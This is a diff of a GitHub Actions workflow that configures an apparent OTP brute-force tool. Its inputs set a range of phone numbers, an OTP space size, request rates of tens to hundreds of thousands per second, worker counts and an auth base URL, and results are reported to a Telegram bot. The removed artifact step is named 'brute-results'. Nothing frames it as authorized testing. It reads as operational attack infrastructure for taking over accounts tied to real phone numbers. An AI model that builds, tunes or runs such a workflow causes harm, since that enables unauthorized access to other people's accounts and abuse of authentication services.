@@ -6,19 +6,19 @@ on:
       start:
         description: 'phone start'
         required: true
-        default: '5350321301'
+        default: '5350321500'
       end:
         description: 'phone end (inclusive)'
         required: true
-        default: '5350321399'
+        default: '5350321600'
       rate:
         description: 'requests per second'
         required: true
-        default: '500000'
-      concurrency:
-        description: 'phones in parallel'
+        default: '50000'
+      workers:
+        description: 'workers per phone'
         required: true
-        default: '100'
+        default: '50'
       otp_max:
         description: 'OTP space size'
         required: true
@@ -27,6 +27,10 @@ on:
         description: 'ct TTL in seconds'
         required: true
         default: '300'
+      reserve_interval_secs:
+        description: 'seconds between reserves'
+        required: true
+        default: '6'
       auth:
         description: 'auth base URL'
         required: true
@@ -76,25 +80,12 @@ jobs:
             -start ${{ inputs.start }} \
             -end ${{ inputs.end }} \
             -rate ${{ inputs.rate }} \
-            -parallel ${{ inputs.concurrency }} \
-            -workers 10 \
+            -workers ${{ inputs.workers }} \
             -otp-max ${{ inputs.otp_max }} \
             -ct-ttl ${{ inputs.ct_ttl_secs }}s \
+            -reserve-interval ${{ inputs.reserve_interval_secs }}s \
             -auth "${{ inputs.auth }}" \
             -timeout-secs ${{ inputs.timeout_secs }} \
             -max-retries ${{ inputs.max_retries }} \
             -tg-token "$TG_TOKEN" \
-            -tg-chat-id "$TG_CHAT_ID" \
-            -state estado.json \
-            -results resultados.ndjson
-
-      - name: Upload results
-        if: always()
-        uses: actions/upload-artifact@v4
-        with:
-          name: brute-results
-          path: |
-            resultados.ndjson
-            estado.json
-          retention-days: 7
-          if-no-files-found: ignore
+            -tg-chat-id "$TG_CHAT_ID"
